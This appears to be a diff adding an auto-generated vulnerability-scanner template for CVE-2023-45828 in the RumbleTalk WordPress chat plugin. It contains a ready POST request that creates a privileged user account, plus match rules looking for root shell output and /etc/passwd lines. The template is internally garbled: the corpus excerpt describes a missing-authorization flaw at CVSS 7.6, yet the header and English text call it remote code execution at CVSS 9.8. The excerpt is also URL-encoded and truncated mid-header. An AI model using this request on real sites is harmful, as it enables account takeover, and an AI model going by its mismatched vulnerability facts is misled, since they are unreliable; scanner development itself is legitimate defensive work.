@@ -1,0 +1,126 @@
+Id:
+VulnIde: 'vuln-Tss-5826'
+Name: 'CVE-2023-45828-'
+CVEId: 'CVE-2023-45828'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/users'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/118.0
+      Accept: application/json, text/plain, */*
+      Content-Type: application/json
+      Authorization: Bearer INSERT BEARER TOKEN!
+      Referer: https://iframe.rumbletalk.com/
+      Te: trailers
+    PostData: |-
+      {"id":null,"username":"test","password":"TestTest123","level":5,"moderatorRoomId":null,"firstName":"test","lastName":"test","email":"test@test","image":"","description":"test","rooms":[],"dispatchConfig":null,"_targetInst":null,"nativeEvent":null,"type":null,"target":null,"currentTarget":null,"eventPhase":null,"bubbles":null,"cancelable":null,"timeStamp":null,"defaultPrevented":null,"isTrusted":null,"view":null,"detail":null,"screenX":null,"screenY":null,"clientX":null,"clientY":null,"ctrlKey":null,"shiftKey":null,"altKey":null,"metaKey":null,"getModifierState":null,"button":null,"buttons":null,"relatedTarget":null,"pageX":null,"pageY":null,"isDefaultPrevented":null,"isPropagationStopped":null,"_dispatchListeners":null,"_dispatchInstances":null,"created":1697532286,"status":1}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2023-45828-
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2023-45828%3Cbr%3E
+  RumbleTalk实时群聊= 6.1.9 -通过收件箱请求缺失授权%3C/p%3E
+  %3Cp%3E#描述：%3Cbr%3E
+  由于在6.1.9（含）之前的版本中对收件箱请求AJAX功能进行功能检查，用于WordPress的RumbleTalk Live Group Chat插件很容易受到未经授权的数据访问、数据修改和数据丢失的影响。这使得具有订阅级及以上访问权限的经过验证的攻击者可以检索或更新令牌、创建、更新、刷新和删除聊天以及创建帐户。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3ESeverity: high
+  CVE ID: CVE-2023-45828
+  CVSS Score: 7.6
+  CVSS Metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:H/A:L
+  Plugin Slug: rumbletalk-chat-a-chat-with-themes
+  WPScan URL: https://www.wpscan.com/plugin/rumbletalk-chat-a-chat-with-themes
+  Reference URL: https://www.wordfence.com/threat-intel/vulnerabilities/id/d9d6e168-a768-4062-9ef1-0be9d6c65c51?source=api-prod
+  %3C/pre%3E
+  %3Cp%3EPod-必须以订阅者身份登录。%3C/p%3E
+  %3Ch2%3E创建一个Rumble帐户。%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /wp-admin/admin-ajax.php?_fs_blog_admin=true HTTP/1.1
+  Host: wordpress.lan
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/118.0
+  Accept: application/json, text/javascript, */*; q=0.01
+  Accept-Language: en-US,en;q=0.5
+  Accept-Encoding: gzip, deflate, br
+  Referer: http://wordpress.lan/wp-admin/options-general.php?page=rumbletalk-chat
+  Content-Type: application/
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-10454）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110454
+  https://github.com/RandomRobbieBF/CVE-2023-45828
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2023-45828-
+    Description: |
+      【语料描述】CVE-2023-45828-
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2023-45828%3Cbr%3E
+      RumbleTalk实时群聊= 6.1.9 -通过收件箱请求缺失授权%3C/p%3E
+      %3Cp%3E#描述：%3Cbr%3E
+      由于在6.1.9（含）之前的版本中对收件箱请求AJAX功能进行功能检查，用于WordPress的RumbleTalk Live Group Chat插件很容易受到未经授权的数据访问、数据修改和数据丢失的影响。这使得具有订阅级及以上访问权限的经过验证的攻击者可以检索或更新令牌、创建、更新、刷新和删除聊天以及创建帐户。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3ESeverity: high
+      CVE ID: CVE-2023-45828
+      CVSS Score: 7.6
+      CVSS Metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:H/A:L
+      Plugin Slug: rumbletalk-chat-a-chat-with-themes
+      WPScan URL: https://www.wpscan.com/plugin/rumbletalk-chat-a-chat-with-themes
+      Reference URL: https://www.wordfence.com/threat-intel/vulnerabilities/id/d9d6e168-a768-4062-9ef1-0be9d6c65c51?source=api-prod
+      %3C/pre%3E
+      %3Cp%3EPod-必须以订阅者身份登录。%3C/p%3E
+      %3Ch2%3E创建一个Rumble帐户。%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /wp-admin/admin-ajax.php?_fs_blog_admin=true HTTP/1.1
+      Host: wordpress.lan
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/118.0
+      Accept: application/json, text/javascript, */*; q=0.01
+      Accept-Language: en-US,en;q=0.5
+      Accept-Encoding: gzip, deflate, br
+      Referer: http://wordpress.lan/wp-admin/options-general.php?page=rumbletalk-chat
+      Content-Type: application/
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-10454）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-10454)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-10454). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
